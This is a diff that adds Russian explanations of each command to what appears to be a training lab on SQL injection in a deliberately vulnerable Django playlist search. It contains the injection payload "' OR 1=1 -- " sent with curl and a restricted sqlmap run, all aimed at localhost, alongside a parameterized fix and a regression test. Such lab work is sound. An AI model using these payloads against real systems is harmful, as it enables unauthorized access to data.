@@ -77,6 +77,13 @@ curl -sS -i http://127.0.0.1:8001/api/v1/openapi.json
 curl -sS http://127.0.0.1:8001/library/ | grep -Ein '<form|search|title|query'
 ```
 
+**Пояснение каждой команды:**
+
+- `curl -sS -i http://127.0.0.1:8001/library/` — Отправляет HTTP-запрос на `http://127.0.0.1:8001/library/`. `-sS` скрывает progress meter и показывает ошибки; `-i` включает status и headers.
+- `curl -sS -i http://127.0.0.1:8001/api/v1/openapi.json` — Отправляет HTTP-запрос на `http://127.0.0.1:8001/api/v1/openapi.json`. `-sS` скрывает progress meter и показывает ошибки; `-i` включает status и headers.
+- `curl -sS http://127.0.0.1:8001/library/ | grep -Ein '<form|search|title|query'` — Отправляет HTTP-запрос на `http://127.0.0.1:8001/library/`. `-sS` скрывает progress meter и показывает ошибки.
+
+
 Учебный обработчик принимает параметр `title`. Следующие команды проверяют его напрямую, без переменных и интерактивных prompts.
 
 
@@ -89,6 +96,13 @@ curl -sS -D lab08-sqli.headers -o lab08-sqli.json -b reader.cookies --get --data
 curl -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http://127.0.0.1:8001/_lab/reference/sqli/playlists/
 ```
 
+**Пояснение каждой команды:**
+
+- `curl -sS -i -b reader.cookies --get --data-urlencode 'title=LAB DAST reader private playlist' http://127.0.0.1:8001/_lab/sqli/playlists/` — Отправляет HTTP-запрос на `http://127.0.0.1:8001/_lab/sqli/playlists/`. `-sS` скрывает progress meter и показывает ошибки; `-i` включает status и headers; `-b` отправляет cookies из jar; `--data-urlencode` кодирует поля формы/query; `--get` помещает параметры в query string.
+- `curl -sS -D lab08-sqli.headers -o lab08-sqli.json -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http://127.0.0.1:8001/_lab/sqli/playlists/` — Отправляет HTTP-запрос на `http://127.0.0.1:8001/_lab/sqli/playlists/`. `-sS` скрывает progress meter и показывает ошибки; `-D` сохраняет headers; `-o` сохраняет body; `-b` отправляет cookies из jar; `--data-urlencode` кодирует поля формы/query; `--get` помещает параметры в query string.
+- `curl -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http://127.0.0.1:8001/_lab/reference/sqli/playlists/` — Отправляет HTTP-запрос на `http://127.0.0.1:8001/_lab/reference/sqli/playlists/`. `-sS` скрывает progress meter и показывает ошибки; `-i` включает status и headers; `-b` отправляет cookies из jar; `--data-urlencode` кодирует поля формы/query; `--get` помещает параметры в query string.
+
+
 Первый запрос — baseline reader. Второй должен раскрыть synthetic owner и reader playlists из-за SQL concatenation. Третий передаёт тот же ввод в ORM reference и должен вернуть ноль совпадений. Сравнивайте JSON и synthetic titles, не только HTTP status.
 
 
@@ -98,6 +112,11 @@ curl -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http:/
 ```bash
 sqlmap -u 'http://127.0.0.1:8001/_lab/sqli/playlists/?title=LAB' --load-cookies=reader.cookies -p title --risk=1 --level=1 --threads=1 --technique=BE --batch --flush-session
 ```
+
+**Пояснение каждой команды:**
+
+- `sqlmap -u 'http://127.0.0.1:8001/_lab/sqli/playlists/?title=LAB' --load-cookies=reader.cookies -p title --risk=1 --level=1 --threads=1 --technique=BE --batch --flush-session` — `sqlmap` тестирует только `title`; `-p` ограничивает параметр, `--risk=1 --level=1` задают минимальную интенсивность, `--threads=1` отключает параллельность, `--technique=BE` выбирает Boolean/Error-based техники, `--batch` отключает prompts.
+
 
 `--load-cookies` читает Netscape cookie jar, созданный Quickstart; `-p title` ограничивает тест одним параметром; `--risk=1 --level=1` оставляют минимальные настройки; `--threads=1` исключает параллелизм; `--technique=BE` ограничивает boolean-based/error-based техники. Не используйте `--dump`, stacked queries или системные таблицы.
 
@@ -110,6 +129,12 @@ sqlmap -u 'http://127.0.0.1:8001/_lab/sqli/playlists/?title=LAB' --load-cookies=
 rg -n "insecure_playlist_search_sql|cursor.execute|LibraryPlaylist.objects.filter|secure_playlist_search_reference|title" transfer config
 docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "from django.db import connection; print('DB_VENDOR=', connection.vendor)"
 ```
+
+**Пояснение каждой команды:**
+
+- `rg -n "insecure_playlist_search_sql|cursor.execute|LibraryPlaylist.objects.filter|secure_playlist_search_reference|title" transfer config` — `rg` ищет вызов/функцию в исходниках и показывает файл/строку.
+- `docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python -c "from django.db import connection; print('DB_VENDOR=', connection.vendor)"` — Команда управляет Compose-профилем. `-f` выбирает базовый Compose и vulnerable overlay; `exec` запускает команду в работающем контейнере.
+
 
 rg -n показывает путь и номер строки; сопоставьте пользовательский параметр с формированием SQL и ORM control. Команда Django печатает только backend name, не подключение и не credentials.
 
@@ -138,6 +163,13 @@ rg -n "SELECT id, title, provider|WHERE profile_id|secure_playlist_search_refere
 docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python manage.py test transfer.tests.test_broken_lab.BrokenLabSqlInjectionTests
 curl.exe -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http://127.0.0.1:8000/_lab/sqli/playlists/
 ```
+
+**Пояснение каждой команды:**
+
+- `rg -n "SELECT id, title, provider|WHERE profile_id|secure_playlist_search_reference" transfer` — `rg` ищет вызов/функцию в исходниках и показывает файл/строку.
+- `docker compose -f compose.yaml -f compose.vulnerable.yaml exec web python manage.py test transfer.tests.test_broken_lab.BrokenLabSqlInjectionTests` — Команда управляет Compose-профилем. `-f` выбирает базовый Compose и vulnerable overlay; `exec` запускает команду в работающем контейнере; `manage.py test` запускает названный regression test.
+- `curl.exe -sS -i -b reader.cookies --get --data-urlencode "title=' OR 1=1 -- " http://127.0.0.1:8000/_lab/sqli/playlists/` — Отправляет HTTP-запрос на `http://127.0.0.1:8000/_lab/sqli/playlists/`. `-sS` скрывает progress meter и показывает ошибки; `-i` включает status и headers; `-b` отправляет cookies из jar; `--data-urlencode` кодирует поля формы/query; `--get` помещает параметры в query string.
+
 
 Тест на broken подтверждает уязвимый fixture, а HTTP 404 на 8000 — только изоляцию учебного endpoint. После исправления параметризованный запрос должен возвращать только записи текущего профиля; ORM control должен продолжать работать.
 
